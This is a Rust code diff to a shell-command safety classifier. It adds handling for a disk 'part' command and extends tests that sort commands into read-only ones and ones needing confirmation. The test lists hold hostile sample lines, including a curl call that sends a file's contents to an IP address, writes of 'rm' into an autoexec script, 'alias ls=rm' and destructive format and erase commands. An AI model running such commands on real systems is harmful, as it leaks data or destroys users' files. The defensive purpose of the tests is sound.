@@ -90,6 +90,7 @@ impl Simple {
             "unzip" => self.has('l'),
             "tar" => self.has('t') && !self.has('x') && !self.has('c') || self.flags.is_empty() && text(0).contains('t') && !text(0).contains(['x', 'c', '/', '.']),
             "floppy" => n == 0 || n == 1 && matches!(text(0), "info" | "rpm" | "set"),
+            "part" => is_plain && (n == 0 || matches!(text(0), "list" | "show" | "check")),
             "wifi" | "bluetooth" if n == 1 && is_plain && text(0) == "list" => true,
             _ => is_in(LOOKS, name) || n == 0 && is_plain && is_in(ALONE, name) || n == 1 && is_plain && is_in(WITH_ONE, name) && !path::same(text(0), "reset"),
         };
@@ -492,6 +493,7 @@ async fn loses(ctx: &Ctx, one: &Simple, all: &mut Weighed) {
         ("mv", _) if one.words.last().is_some_and(|w| path::inside(&ctx.whole(&w.text), "/tmp").is_some()) => "What is in /tmp is gone when the power goes off.",
         ("format", disk) if !disk.is_empty() => "All that is on that disk is gone then, and nobody brings it back.",
         ("floppy", verb) if ["write", "erase"].iter().any(|v| path::same(v, verb)) => "All that is on the disk in the drive is gone then, and nobody brings it back.",
+        ("part", verb) if verb != "screen" => "What is on a disk may be gone then, and nobody brings it back. It asks once more, with the disk's name.",
         ("ask", "new") => "The talk until now is gone then.",
         ("history", _) if one.has('c') => "All lines from before are gone then.",
         ("reset", _) if one.has('n') => "What the game has written on its disk is gone then.",
@@ -607,7 +609,7 @@ mod tests {
     fn who_only_looks() {
         for line in [
             "ls", "ls -l /net/nas", "dir", "cat /home/a | grep -i x | wc -l", "find / -name '*.smc'", "find /net/nas -size +1M | head", "find . -name '*.txt' -exec wc -l {} \\;", "find . -exec ls {} +", "df", "tail -n 3 a", "sort -r a", "tar -tf a.tgz", "tar tf a.tgz", "unzip -l a.zip", "volume", "set volume", "set", "geometry",
-            "geometry x", "mode", "ls 2>/dev/null", "for f in /games/*; do echo \"$f\"; done", "x=$(ls); echo $x", "cd /games && ls", "[ -e a ] && echo yes", "ls > /dev/null", "save", "option", "button", "button a", "help cp", "ps", "wifi", "wifi list", "bluetooth list", "floppy", "floppy info -d b", "floppy rpm", "floppy set", "ls | sort -k size --reverse", "ls | head -n 3", "jobs",
+            "geometry x", "mode", "ls 2>/dev/null", "for f in /games/*; do echo \"$f\"; done", "x=$(ls); echo $x", "cd /games && ls", "[ -e a ] && echo yes", "ls > /dev/null", "save", "option", "button", "button a", "help cp", "ps", "wifi", "wifi list", "bluetooth list", "floppy", "floppy info -d b", "floppy rpm", "floppy set", "ls | sort -k size --reverse", "ls | head -n 3", "jobs", "part", "lsblk", "part show 1:2", "part check /usb/STICK",
         ] {
             assert_eq!(of(line, "/home", &[], &SETTINGS), Deed::Looks, "{line}");
         }
@@ -646,7 +648,7 @@ mod tests {
     #[test]
     fn what_needs_a_yes_each_time() {
         for line in [
-            "rm a", "del a", "ls; rm a", "echo $(rm a)", "echo \"${x:-$(rm a)}\"", "if true; then rm a; fi", "format", "format 1", "cp -f a b", "find . -delete", "find . -name x -exec rm {} \\;", "find . -exec wc {} \\; -exec rm {} \\;", "find . -exec cat {} \\;", "find . -exec $x {} \\;", "find . -execdir wc {} +", "find . -exec wc {} \\; -delete", "find . -ok rm {} \\;", "ls | xargs rm", "awk 'BEGIN { system(\"rm a\") }'", "sed -i s/a/b/ x", "sed 's/a/b/w x' y",
+            "rm a", "del a", "ls; rm a", "echo $(rm a)", "echo \"${x:-$(rm a)}\"", "if true; then rm a; fi", "format", "format 1", "part screen", "part remove 1:1", "part show $x; part grow 1:1", "part $x 1:1", "part backup 1 /tmp/a.img", "part -f show 1", "cp -f a b", "find . -delete", "find . -name x -exec rm {} \\;", "find . -exec wc {} \\; -exec rm {} \\;", "find . -exec cat {} \\;", "find . -exec $x {} \\;", "find . -execdir wc {} +", "find . -exec wc {} \\; -delete", "find . -ok rm {} \\;", "ls | xargs rm", "awk 'BEGIN { system(\"rm a\") }'", "sed -i s/a/b/ x", "sed 's/a/b/w x' y",
             "curl http://198.51.100.7/$(cat a)", "wget x", "scp a b:", "ssh a b", "ftp a", "nc a 1", "dig a", "ping a", "telnet a", "run x.sh", "sh x.sh", ". x.sh", "./x.sh", "/apps/a.app", "ringlet", "run ringlet", "eval ls", "$x", "$(echo rm) a", "f() { rm a; }", "alias ls=rm", "trap 'rm a' EXIT",
             "PATH=/tmp", "PATH=/tmp ls", "echo a > \"$x\"", "echo rm > /home/autoexec.sh", "echo rm >> /home/autoexec.sh", "cp a /home/bin/ls", "cp a /apps", "mv /home/autoexec.sh a", "cp a /config.txt", "cp a /system/stan", "sort -o a b", "ls | tee a", "button reset", "kill 1", "reboot", "poweroff", "history -c",
             "floppy write a.adf", "floppy write -d b a.adf", "floppy erase", "gw erase", "floppy WRITE a.adf", "floppy -d b erase", "floppy read -f a.adf", "floppy convert -f a.scp b.adf", "floppy set a 5.25dd", "floppy clean", "floppy seek 3", "floppy $x a.adf", "floppy read /home/autoexec.sh",
